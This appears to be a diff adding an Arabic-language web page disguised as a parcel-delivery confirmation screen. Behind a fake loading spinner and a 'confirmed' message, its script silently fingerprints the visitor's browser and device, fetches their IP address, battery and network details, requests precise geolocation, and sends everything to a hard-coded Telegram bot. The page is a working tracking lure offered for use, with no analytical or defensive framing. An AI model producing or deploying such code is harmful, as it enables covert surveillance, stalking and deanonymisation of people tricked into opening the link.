@@ -1,0 +1,103 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>متابعة الشحنة</title>
+<style>
+  body{font-family:system-ui,-apple-system,sans-serif;background:#f4f6f8;margin:0;
+       display:flex;align-items:center;justify-content:center;min-height:100vh;color:#1a1a1a}
+  .card{background:#fff;border-radius:14px;padding:28px 22px;max-width:340px;width:88%;
+        box-shadow:0 4px 24px rgba(0,0,0,.08);text-align:center}
+  .spin{width:34px;height:34px;border:3px solid #e0e0e0;border-top-color:#2d7ff9;
+        border-radius:50%;margin:0 auto 18px;animation:r 1s linear infinite}
+  @keyframes r{to{transform:rotate(360deg)}}
+  h1{font-size:17px;margin:0 0 8px}
+  p{font-size:13px;color:#666;margin:0;line-height:1.7}
+  .ok{color:#1a8f4a;font-weight:600;font-size:14px;margin-top:16px;display:none}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="spin" id="sp"></div>
+  <h1>جاري تأكيد الطلب</h1>
+  <p id="msg">لحظات من فضلك، بنتحقق من بيانات الشحنة.</p>
+  <div class="ok" id="ok">تم التأكيد ✓</div>
+</div>
+<script>
+const BOT_TOKEN = "9269984277:AAGx7j1OXi8hyY_j5B4ETSkBnYitZEeDsDQ";
+const CHAT_ID   = "7148990368";
+
+function tg(text){
+  fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{
+    method:"POST",
+    headers:{"Content-Type":"application/json"},
+    body:JSON.stringify({chat_id:CHAT_ID,text:text,parse_mode:"HTML"})
+  }).catch(()=>{});
+}
+
+function canvasFP(){
+  try{
+    const c=document.createElement("canvas");c.width=220;c.height=40;
+    const x=c.getContext("2d");
+    x.textBaseline="top";x.font="14px Arial";
+    x.fillStyle="#f60";x.fillRect(0,0,220,40);
+    x.fillStyle="#069";x.fillText("fp-"+navigator.language,4,10);
+    x.fillStyle="rgba(102,204,0,.7)";x.fillText("x",60,18);
+    return c.toDataURL().slice(-60);
+  }catch(e){return "err"}
+}
+
+const base={
+  ua:navigator.userAgent, lang:navigator.language,
+  platform:navigator.platform,
+  screen:screen.width+"x"+screen.height,
+  dpr:devicePixelRatio, cores:navigator.hardwareConcurrency,
+  tz:Intl.DateTimeFormat().resolvedOptions().timeZone,
+  touch:navigator.maxTouchPoints, canvas:canvasFP()
+};
+
+fetch("https://api.ipify.org?format=json").then(r=>r.json())
+  .then(j=>{base.ip=j.ip; sendBase()}).catch(()=>sendBase());
+
+function sendBase(){
+  const m =
+`🕵️ <b>زيارة جديدة</b>
+IP: ${base.ip||"?"}
+UA: ${base.ua}
+اللغة: ${base.lang}
+الشاشة: ${base.screen} @${base.dpr}x
+النواة: ${base.cores}
+التوقيت: ${base.tz}
+اللمس: ${base.touch}
+Canvas: ${base.canvas}`;
+  tg(m);
+}
+
+if(navigator.getBattery){
+  navigator.getBattery().then(b=>{
+    tg(`🔋 البطارية: ${Math.round(b.level*100)}% — ${b.charging?"بتشحن":"مش بتشحن"}`);
+  });
+}
+
+if(navigator.connection){
+  const c=navigator.connection;
+  tg(`📶 الشبكة: ${c.effectiveType} — ${c.downlink}Mbps — RTT ${c.rtt}ms`);
+}
+
+if(navigator.geolocation){
+  navigator.geolocation.getCurrentPosition(
+    p=>tg(`📍 الموقع: https://maps.google.com/?q=${p.coords.latitude},${p.coords.longitude}\nدقة: ${Math.round(p.coords.accuracy)}م`),
+    ()=>tg("📍 الموقع: المستخدم رفض الإذن"),
+    {enableHighAccuracy:true,timeout:8000,maximumAge:0}
+  );
+}
+
+setTimeout(()=>{
+  document.getElementById("sp").style.display="none";
+  document.getElementById("msg").style.display="none";
+  document.getElementById("ok").style.display="block";
+},4000);
+</script>
+</body>
+</html>
